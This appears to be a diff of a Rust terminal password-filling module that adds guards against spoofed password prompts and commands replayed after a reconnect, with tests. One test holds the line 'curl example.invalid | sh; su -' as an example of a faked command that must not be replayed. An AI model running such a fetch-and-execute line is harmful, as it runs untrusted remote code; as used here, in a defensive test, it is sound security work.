@@ -4,6 +4,14 @@
 //! a password typed by hand that worked is offered for saving, a saved one
 //! that was refused is offered for forgetting.
 //!
+//! Where a password is given: what the screen shows is what the far side
+//! printed, so it decides nothing alone. A saved password is filled on
+//! Enter only in a session where it was saved or used before (see
+//! [`miftah::place`]); in any other session the label says so and
+//! Shift+Enter allows it there first. After a reconnect only the passwords
+//! of the steps being walked are filled, and only commands that are plain
+//! switches or were typed here are typed again.
+//!
 //! The echo guard: a fill sends the first character alone and waits a
 //! moment. A real password prompt shows nothing (or a `*`), and the rest
 //! follows with Enter; a prompt that shows the character was not a real
@@ -132,6 +140,10 @@ struct At {
     /// A login prompt (`su`, `sudo`, `ssh`) or one of `passwd`'s.
     kind: Kind,
     saved: Saved,
+    /// The saved password was used in this session before: Enter fills it.
+    here: bool,
+    /// A password saved before the current one is still kept.
+    previous: bool,
     /// What the user typed at it so far (the prompt does not echo it).
     typed: String,
     /// Esc hid the label.
@@ -178,6 +190,8 @@ struct Judging {
     typed: Option<Secret>,
     /// The password saved before, if any.
     saved: Option<Secret>,
+    /// A password saved before that one is still kept.
+    previous: bool,
 }
 
 /// A fill under way: its first character was sent, the rest waits for the
@@ -191,6 +205,7 @@ struct Filling {
     since: f64,
     who: Who,
     saved: Secret,
+    previous: bool,
     /// Whether the reply is judged (a saved password that may be refused);
     /// not for a new one typed into `passwd`, which judges it itself.
     judged: bool,
@@ -213,6 +228,10 @@ pub enum Notice {
     Save(Who, Secret),
     /// The saved password was refused: forget it?
     Refused(Who),
+    /// The saved password was refused, and the one saved before it is
+    /// still kept (a change with `passwd` that did not really happen, or a
+    /// save over it): put that one back?
+    RefusedNew(Who),
     /// The prompt showed the first character of a fill: it was not a real
     /// password prompt, and the rest was not sent.
     Echoed(Who),
@@ -241,6 +260,9 @@ pub enum Label {
     Change(String),
     /// At `passwd`'s `New password:`: Enter sets a generated one.
     Generate(String),
+    /// A password of this user is saved, but was never used in this
+    /// session: Shift+Enter allows it here.
+    Elsewhere(String),
 }
 
 /// A server the user went on to with `ssh` inside the pane.
@@ -255,8 +277,35 @@ pub struct Hop {
     pub password: Option<Secret>,
 }
 
-/// A finished keychain lookup: the key and what was saved under it.
-type Found = (String, Option<Secret>);
+/// A finished keychain lookup: the key, what was saved under it, whether
+/// it was used in the session asked about, and whether the password saved
+/// before it is still kept.
+type Found = (String, Option<Secret>, bool, bool);
+
+/// Add `place` to the sessions the password of `who` is filled in.
+fn allow(store: &dyn SecretStore, who: &Who, place: &str) {
+    let key = who.places_key();
+    let known = store.get(&key, SecretKind::Password).ok().flatten();
+    let mut places: Vec<String> =
+        known.iter().flat_map(|known| known.expose().lines()).map(str::to_owned).collect();
+    if !places.iter().any(|known| known == place) {
+        places.push(place.to_owned());
+        let _ = store.set(&key, SecretKind::Password, Secret::new(places.join("\n")));
+    }
+}
+
+/// Save `new` as the password of `who`, used in `place`. A password saved
+/// before is kept beside it until a login with the new one worked: what
+/// said the new one is right was text on the screen.
+fn save(store: &dyn SecretStore, who: &Who, new: Secret, place: &str) -> marsa_core::Result<()> {
+    let old = store.get(&who.key(), SecretKind::Password).ok().flatten();
+    if let Some(old) = old.filter(|old| *old != new) {
+        let _ = store.set(&who.previous_key(), SecretKind::Password, old);
+    }
+    store.set(&who.key(), SecretKind::Password, new)?;
+    allow(store, who, place);
+    Ok(())
+}
 
 /// Miftah's state for one pane.
 pub struct Watch {
@@ -280,6 +329,13 @@ pub struct Watch {
     arrived: bool,
     /// The passwords `ssh` took on the trail, by whom it asked for.
     logins: Vec<(Who, Secret)>,
+    /// The session's name (see [`miftah::place`]), as of the last update.
+    place: String,
+    /// What was typed here since the last Enter, while it is certain: text
+    /// alone, nothing recalled or completed by the shell.
+    keys: Option<String>,
+    /// The command typed here letter by letter before the last Enter.
+    typed_line: Option<String>,
     at: Option<At>,
     judging: Option<Judging>,
     filling: Option<Filling>,
@@ -310,6 +366,9 @@ impl Watch {
             at_prompt: false,
             arrived: false,
             logins: Vec::new(),
+            place: String::new(),
+            keys: Some(String::new()),
+            typed_line: None,
             at: None,
             judging: None,
             filling: None,
@@ -342,10 +401,15 @@ impl Watch {
                 self.ran.as_ref().map(|ran| (&ran.at, &ran.command)),
             );
         }
-        while let Ok((key, secret)) = self.found.1.try_recv() {
-            trace!("keychain {key}: {}", if secret.is_some() { "saved" } else { "nothing saved" });
+        self.place = miftah::place(session);
+        while let Ok((key, secret, here, previous)) = self.found.1.try_recv() {
+            trace!(
+                "keychain {key}: {}, used in this session before: {here}",
+                if secret.is_some() { "saved" } else { "nothing saved" }
+            );
             if let Some(at) = self.at.as_mut().filter(|at| at.who.key() == key) {
                 at.saved = secret.map_or(Saved::None, Saved::Some);
+                (at.here, at.previous) = (here, previous);
             }
         }
         if self.filling.is_some() {
@@ -356,7 +420,13 @@ impl Watch {
         let before = (self.at_prompt, self.trail.steps().len());
         self.at_prompt = here.is_some();
         if let Some(here) = here {
-            let via = self.ran.as_ref().map(|ran| ran.command.as_str());
+            // The way there is typed again after a reconnect: only what
+            // was typed here, or does nothing but switch (the screen could
+            // show any command as the one that was run).
+            let typed = self.typed_line.as_deref();
+            let via = self.ran.as_ref().map(|ran| ran.command.as_str()).filter(|command| {
+                miftah::plain_switch(command) || typed.is_some_and(|typed| typed == *command)
+            });
             self.trail.observe(&here, via);
             self.arrived = true;
             self.prompt_row = Some(view.cursor_row);
@@ -441,9 +511,31 @@ impl Watch {
             return self.stop(awaited, "its prompt did not come");
         }
         let at = self.at.as_ref()?;
+        // Only the password this step asks for, and only where it was used
+        // before: a prompt for anyone else's is not answered by itself.
+        let wanted = replay.next.checked_sub(1).and_then(|before| {
+            let (before, step) = (replay.steps.get(before)?, replay.steps.get(replay.next)?);
+            let command = step.via.clone()?;
+            let sudo = command.split_whitespace().next() == Some("sudo");
+            let line = Line { at: Some(before.who.clone()), command };
+            let asked = miftah::whose(&miftah::Prompt::Bare, Some(&line), &before.who);
+            Some((asked, sudo.then(|| before.who.clone())))
+        });
+        let expected = wanted.as_ref().is_some_and(|(asked, sudo)| {
+            asked.as_ref() == Some(&at.who) || sudo.as_ref() == Some(&at.who)
+        });
+        // Before the first step's own prompt there is nothing of the walk yet.
+        wanted.as_ref()?;
+        if !expected {
+            let who = at.who.clone();
+            return self.stop(who, "a password was asked that this step does not need");
+        }
         match &at.saved {
             Saved::Looking => None,
             Saved::None => self.stop(awaited, "no password is saved for this step"),
+            Saved::Some(_) if !at.here => {
+                self.stop(awaited, "its password was not used in this session before")
+            }
             Saved::Some(_) => {
                 let at = self.at.take()?;
                 self.fill(at, view, now)
@@ -485,7 +577,8 @@ impl Watch {
             bytes.push(b'\r');
             if filling.judged {
                 let (row, who, saved) = (filling.row, filling.who, Some(filling.saved));
-                self.judging = Some(Judging { row, who, since: now, typed: None, saved });
+                let previous = filling.previous;
+                self.judging = Some(Judging { row, who, since: now, typed: None, saved, previous });
             }
             return Some(bytes);
         }
@@ -493,7 +586,8 @@ impl Watch {
         // saved password.
         let (row, who) = (filling.row, filling.who.clone());
         let (saved, typed, kind) = (Saved::None, String::new(), Kind::Login);
-        self.at = Some(At { row, who, kind, saved, typed, hidden: true });
+        let (here, previous) = (false, false);
+        self.at = Some(At { row, who, kind, saved, here, previous, typed, hidden: true });
         self.notice_lines = 0;
         self.notice = Some(Notice::Echoed(filling.who));
         // Take back the character that showed, when it is still on the line.
@@ -564,7 +658,8 @@ impl Watch {
             Kind::Passwd(_) => Saved::None,
         };
         let (row, typed) = (view.cursor_row, String::new());
-        self.at = Some(At { row, who, kind, saved, typed, hidden: false });
+        let (here, previous) = (false, false);
+        self.at = Some(At { row, who, kind, saved, here, previous, typed, hidden: false });
     }
 
     /// Changing a password with `passwd`: at `New password:` and `Retype
@@ -585,10 +680,13 @@ impl Watch {
             return match miftah::passwd_outcome(&after, &view.before_cursor)? {
                 Outcome::Worked => {
                     let rotation = self.rotation.take()?;
-                    let (store, key, new) = (self.store.clone(), who.key(), rotation.new);
-                    // The keychain may block: off the UI thread.
+                    let (store, new) = (self.store.clone(), rotation.new);
+                    let (whose, place) = (who.clone(), self.place.clone());
+                    // The keychain may block: off the UI thread. The old
+                    // password is kept until the new one logged in: that
+                    // `passwd` took it is only what the screen says.
                     std::thread::spawn(move || {
-                        let _ = store.set(&key, SecretKind::Password, new);
+                        let _ = save(&*store, &whose, new, &place);
                     });
                     self.changes.push(Change::Saved(who.clone()));
                     self.notice_lines = 0;
@@ -640,6 +738,7 @@ impl Watch {
     fn look_up(&self, who: &Who) {
         let (store, key, send, wake) =
             (self.store.clone(), who.key(), self.found.0.clone(), self.wake.clone());
+        let (places, previous, place) = (who.places_key(), who.previous_key(), self.place.clone());
         // The keychain may block (D-Bus, an unlock dialog).
         trace!("looking up {key} in the keychain");
         std::thread::spawn(move || {
@@ -650,10 +749,34 @@ impl Watch {
                     None
                 }
             };
-            if send.send((key, secret)).is_ok() {
+            let get = |key: &str| store.get(key, SecretKind::Password).ok().flatten();
+            let known = secret.as_ref().and_then(|_| get(&places));
+            let here = known.is_some_and(|known| known.expose().lines().any(|l| l == place));
+            let previous = secret.is_some() && get(&previous).is_some();
+            if send.send((key, secret, here, previous)).is_ok() {
                 wake();
             }
         });
+    }
+
+    /// Shift+Enter at a password saved for use elsewhere: it may be filled
+    /// in this session from now on (Enter then fills it). True if that was
+    /// offered (the key is then not sent).
+    pub fn confirm(&mut self) -> bool {
+        if !matches!(self.label(), Some(Label::Elsewhere(_))) {
+            return false;
+        }
+        let Some(at) = self.at.as_mut() else { return false };
+        at.here = true;
+        let (store, who, place) = (self.store.clone(), at.who.clone(), self.place.clone());
+        std::thread::spawn(move || allow(&*store, &who, &place));
+        true
+    }
+
+    /// A password prompt is at the cursor: what is typed now is a
+    /// password, and goes to this pane alone.
+    pub fn at_password(&self) -> bool {
+        self.at.is_some()
     }
 
     fn judge(&mut self, view: &View, now: f64) {
@@ -683,6 +806,13 @@ impl Watch {
             self.logins.retain(|(who, _)| *who != judging.who);
             self.logins.push((judging.who.clone(), used.clone()));
         }
+        if outcome == Outcome::Worked && judging.typed.is_none() && judging.previous {
+            // The saved password logged in: the one before it can go.
+            let (store, key) = (self.store.clone(), judging.who.previous_key());
+            std::thread::spawn(move || {
+                let _ = store.delete(&key, SecretKind::Password);
+            });
+        }
         self.notice_lines = 0;
         self.notice = match (outcome, judging.typed) {
             (Outcome::Worked, Some(typed))
@@ -690,6 +820,7 @@ impl Watch {
             {
                 Some(Notice::Save(judging.who, typed))
             }
+            (Outcome::Refused, None) if judging.previous => Some(Notice::RefusedNew(judging.who)),
             (Outcome::Refused, None) => Some(Notice::Refused(judging.who)),
             _ => None,
         };
@@ -708,6 +839,9 @@ impl Watch {
         let saved = matches!(at.saved, Saved::Some(_));
         match at.kind {
             _ if self.rotation.is_some() => None,
+            Kind::Login | Kind::Passwd(Passwd::Current) if saved && !at.here => {
+                Some(Label::Elsewhere(at.who.label()))
+            }
             Kind::Login => saved.then(|| Label::Ready(at.who.label())),
             Kind::Passwd(Passwd::Current) => saved.then(|| Label::Change(at.who.label())),
             Kind::Passwd(Passwd::New) => Some(Label::Generate(at.who.label())),
@@ -719,10 +853,12 @@ impl Watch {
     /// first character to send in place of the Enter (the echo guard sends
     /// the rest); a password typed by hand starts watching for the reply.
     pub fn enter(&mut self, view: &View, now: f64) -> Option<Vec<u8>> {
+        let typed_line = self.keys.replace(String::new());
         let Some(at) = self.at.take() else {
             if miftah::ssh_question(&view.cursor_line) {
                 return None;
             }
+            self.typed_line = typed_line.map(|line| line.trim().to_owned());
             let line = miftah::line(&view.cursor_line);
             if !self.answers_ssh(&view.cursor_line, &line) {
                 self.ran = Some(line);
@@ -758,10 +894,12 @@ impl Watch {
                 return None;
             }
             let typed = Some(Secret::new(at.typed));
-            self.judging = Some(Judging { row: at.row, who: at.who, since: now, typed, saved });
+            let (row, who, previous) = (at.row, at.who, at.previous);
+            self.judging = Some(Judging { row, who, since: now, typed, saved, previous });
             return None;
         }
-        if at.hidden {
+        // A password never used in this session waits for Shift+Enter.
+        if at.hidden || (saved.is_some() && !at.here) {
             return None;
         }
         match at.kind {
@@ -795,28 +933,49 @@ impl Watch {
         let rest = Secret::new(chars.as_str());
         let before = view.before_cursor.clone();
         let judged = matches!(at.kind, Kind::Login | Kind::Passwd(Passwd::Current));
-        let (row, who) = (at.row, at.who);
-        self.filling = Some(Filling { row, before, rest, since: now, who, saved, judged });
+        let (row, who, previous) = (at.row, at.who, at.previous);
+        let filling = Filling { row, before, rest, since: now, who, saved, previous, judged };
+        self.filling = Some(filling);
         Some(first)
     }
 
-    /// Text typed or pasted: at a prompt it is (part of) the password.
+    /// Text typed or pasted: at a prompt it is (part of) the password,
+    /// elsewhere (part of) a command.
     pub fn typed(&mut self, text: &str) {
-        if let Some(at) = &mut self.at {
-            at.typed.push_str(text);
+        match &mut self.at {
+            Some(at) => at.typed.push_str(text),
+            None => {
+                if let Some(keys) = &mut self.keys {
+                    keys.push_str(text);
+                }
+            }
         }
     }
 
     pub fn backspace(&mut self) {
-        if let Some(at) = &mut self.at {
-            at.typed.pop();
+        match &mut self.at {
+            Some(at) => drop(at.typed.pop()),
+            None => {
+                if let Some(keys) = &mut self.keys {
+                    keys.pop();
+                }
+            }
         }
     }
 
     /// Ctrl+C or Ctrl+U: what was typed at the prompt is gone.
     pub fn cancel_typed(&mut self) {
-        if let Some(at) = &mut self.at {
-            at.typed.clear();
+        match &mut self.at {
+            Some(at) => at.typed.clear(),
+            None => self.keys = Some(String::new()),
+        }
+    }
+
+    /// A key that lets the shell change the line (an arrow, Tab, a control
+    /// key): what the line holds is no longer known from the keys alone.
+    pub fn other_key(&mut self) {
+        if self.at.is_none() {
+            self.keys = None;
         }
     }
 
@@ -840,13 +999,23 @@ impl Watch {
         trace!("answer {yes} to {:?}", std::mem::discriminant(&notice));
         match (notice, yes) {
             (Notice::Save(who, secret), true) => {
-                let saved = self.store.set(&who.key(), SecretKind::Password, secret);
+                let saved = save(&*self.store, &who, secret, &self.place);
                 trace!("saving {}: {saved:?}", who.key());
                 saved?;
                 Ok(Some(Change::Saved(who)))
             }
+            (Notice::RefusedNew(who), true) => {
+                let previous = who.previous_key();
+                if let Some(old) = self.store.get(&previous, SecretKind::Password)? {
+                    self.store.set(&who.key(), SecretKind::Password, old)?;
+                    self.store.delete(&previous, SecretKind::Password)?;
+                }
+                Ok(Some(Change::Saved(who)))
+            }
             (Notice::Refused(who), true) => {
                 self.store.delete(&who.key(), SecretKind::Password)?;
+                self.store.delete(&who.places_key(), SecretKind::Password)?;
+                self.store.delete(&who.previous_key(), SecretKind::Password)?;
                 Ok(Some(Change::Forgot(who)))
             }
             _ => Ok(None),
@@ -907,9 +1076,14 @@ mod tests {
         panic!("the lookup never ended");
     }
 
+    /// A store with `password` saved under `key` and used in the tests'
+    /// session before.
     fn store_with(key: &str, password: &str) -> Arc<MemoryStore> {
         let store = Arc::new(MemoryStore::new());
         store.set(key, SecretKind::Password, Secret::new(password)).unwrap();
+        let places = key.replacen(miftah::KEY_PREFIX, miftah::PLACES_PREFIX, 1);
+        let place = Secret::new(miftah::place(&session()));
+        store.set(&places, SecretKind::Password, place).unwrap();
         store
     }
 
@@ -1216,6 +1390,133 @@ mod tests {
         assert!(!watch.restoring(), "back where it was");
         assert_eq!(watch.trail().text().unwrap(), "deploy@web1 → root@web1");
         assert_eq!(watch.notice, None);
+    }
+
+    /// The password of another server is saved, and this server prints
+    /// that server's prompt: nothing is filled on Enter, and nothing by
+    /// itself after a reconnect.
+    #[test]
+    fn a_password_never_used_in_this_session_is_not_given_on_enter() {
+        let store = Arc::new(MemoryStore::new());
+        let other = Who::new("root", "prod-db");
+        save(&*store, &other, Secret::new("s3cret"), "ops@prod-db").unwrap();
+        let mut watch = Watch::new(store.clone(), || {});
+        watch.update(&view(&["deploy@web1:~$ "]), &session(), 0.0);
+        watch.enter(&view(&["deploy@web1:~$ cat notes.txt"]), 0.0);
+        let faked = view(&["deploy@web1:~$ cat notes.txt", "root@prod-db's password: "]);
+        settle(&mut watch, &faked);
+        assert_eq!(watch.label(), Some(Label::Elsewhere("root @ prod-db".into())));
+        assert_eq!(watch.enter(&faked, 1.0), None, "Enter fills nothing");
+        assert!(!watch.filling());
+
+        // Shift+Enter allows it here; from then on Enter fills it.
+        settle(&mut watch, &faked);
+        assert!(watch.confirm());
+        assert_eq!(watch.label(), Some(Label::Ready("root @ prod-db".into())));
+        assert_eq!(watch.enter(&faked, 2.0), Some(b"s".to_vec()));
+        for _ in 0..200 {
+            let places = store.get(&other.places_key(), SecretKind::Password).unwrap().unwrap();
+            if places.expose().lines().any(|place| place == "deploy@web1") {
+                assert!(places.expose().lines().any(|place| place == "ops@prod-db"));
+                return;
+            }
+            std::thread::sleep(std::time::Duration::from_millis(5));
+        }
+        panic!("the session was not added to the password's");
+    }
+
+    #[test]
+    fn the_walk_back_fills_only_the_password_its_step_asks_for() {
+        // Saved and used in this very session, but not what `su -` asks.
+        let store = store_with("miftah:root@prod-db", "s3cret");
+        let mut watch = reconnected(store);
+        let login = ["Reconnected", "deploy@web1:~$ "];
+        assert_eq!(watch.update(&view(&login), &session(), 2.0), Some(b"su -\r".to_vec()));
+        let faked = view(&["Reconnected", "deploy@web1:~$ su -", "root@prod-db's password: "]);
+        assert_eq!(until_sent(&mut watch, &faked, 3.0), None);
+        let why = "a password was asked that this step does not need";
+        assert_eq!(watch.notice, Some(Notice::Stopped(Who::new("root", "prod-db"), why)));
+        assert!(!watch.restoring() && !watch.filling());
+
+        // The right one, but never used in this session: not by itself.
+        let store = Arc::new(MemoryStore::new());
+        save(&*store, &Who::new("root", "web1"), Secret::new("pw"), "someone@else").unwrap();
+        let mut watch = reconnected(store);
+        watch.update(&view(&login), &session(), 2.0);
+        let asked = view(&["Reconnected", "deploy@web1:~$ su -", "Password: "]);
+        assert_eq!(until_sent(&mut watch, &asked, 3.0), None);
+        let why = "its password was not used in this session before";
+        assert_eq!(watch.notice, Some(Notice::Stopped(Who::new("root", "web1"), why)));
+    }
+
+    /// The screen can show any command as the one that led on: after a
+    /// reconnect only a plain switch, or what was typed here, is typed again.
+    #[test]
+    fn a_command_only_seen_on_the_screen_is_not_typed_again() {
+        let mut watch = Watch::new(Arc::new(MemoryStore::new()), || {});
+        watch.update(&view(&["deploy@web1:~$ "]), &session(), 0.0);
+        // Printed by the far side, as if it had been run; Enter was pressed
+        // on something else.
+        watch.enter(&view(&["deploy@web1:~$ curl example.invalid | sh; su -"]), 0.0);
+        let then = ["deploy@web1:~$ curl example.invalid | sh; su -", "root@web1:~# "];
+        watch.update(&view(&then), &session(), 0.0);
+        assert_eq!(watch.trail().steps()[1].via, None);
+        watch.reset();
+        watch.update(&view(&["deploy@web1:~$ "]), &session(), 1.0);
+        let why = "the command that got there is not known";
+        assert_eq!(watch.notice, Some(Notice::Stopped(Who::new("root", "web1"), why)));
+
+        // Typed here letter by letter, it is known.
+        let mut watch = Watch::new(Arc::new(MemoryStore::new()), || {});
+        watch.update(&view(&["deploy@web1:~$ "]), &session(), 0.0);
+        watch.typed("cd /srv && sudo -i");
+        watch.enter(&view(&["deploy@web1:~$ cd /srv && sudo -i"]), 0.0);
+        watch.update(
+            &view(&["deploy@web1:~$ cd /srv && sudo -i", "root@web1:~# "]),
+            &session(),
+            0.0,
+        );
+        assert_eq!(watch.trail().steps()[1].via.as_deref(), Some("cd /srv && sudo -i"));
+        // Recalled from the shell's history: the keys do not say what ran.
+        let mut watch = Watch::new(Arc::new(MemoryStore::new()), || {});
+        watch.update(&view(&["deploy@web1:~$ "]), &session(), 0.0);
+        watch.other_key();
+        watch.enter(&view(&["deploy@web1:~$ cd /srv && sudo -i"]), 0.0);
+        watch.update(
+            &view(&["deploy@web1:~$ cd /srv && sudo -i", "root@web1:~# "]),
+            &session(),
+            0.0,
+        );
+        assert_eq!(watch.trail().steps()[1].via, None);
+    }
+
+    /// `passwd` seemed to take a new password, but a login with it fails:
+    /// the one saved before is still there to put back.
+    #[test]
+    fn a_password_saved_over_another_keeps_that_one_until_it_logged_in() {
+        let store = store_with("miftah:postgres@db", "old");
+        let who = Who::new("postgres", "db");
+        save(&*store, &who, Secret::new("new"), "deploy@web1").unwrap();
+        let previous =
+            |store: &MemoryStore| store.get(&who.previous_key(), SecretKind::Password).unwrap();
+        assert_eq!(previous(&store), Some(Secret::new("old")));
+        let mut watch = Watch::new(store.clone(), || {});
+        watch.enter(&view(&["alice@db:~$ su - postgres"]), 0.0);
+        let prompt = view(&["alice@db:~$ su - postgres", "Password: "]);
+        settle(&mut watch, &prompt);
+        assert_eq!(watch.enter(&prompt, 1.0), Some(b"n".to_vec()));
+        watch.update(&prompt, &session(), 1.1 + GUARD_SECONDS);
+        let refused = [
+            "alice@db:~$ su - postgres",
+            "Password: ",
+            "su: Authentication failure",
+            "alice@db:~$ ",
+        ];
+        watch.update(&view(&refused), &session(), 4.0);
+        assert_eq!(watch.notice, Some(Notice::RefusedNew(who.clone())));
+        assert_eq!(watch.answer(true).unwrap(), Some(Change::Saved(who.clone())));
+        assert_eq!(store.get(&who.key(), SecretKind::Password).unwrap(), Some(Secret::new("old")));
+        assert_eq!(previous(&store), None);
     }
 
     #[test]
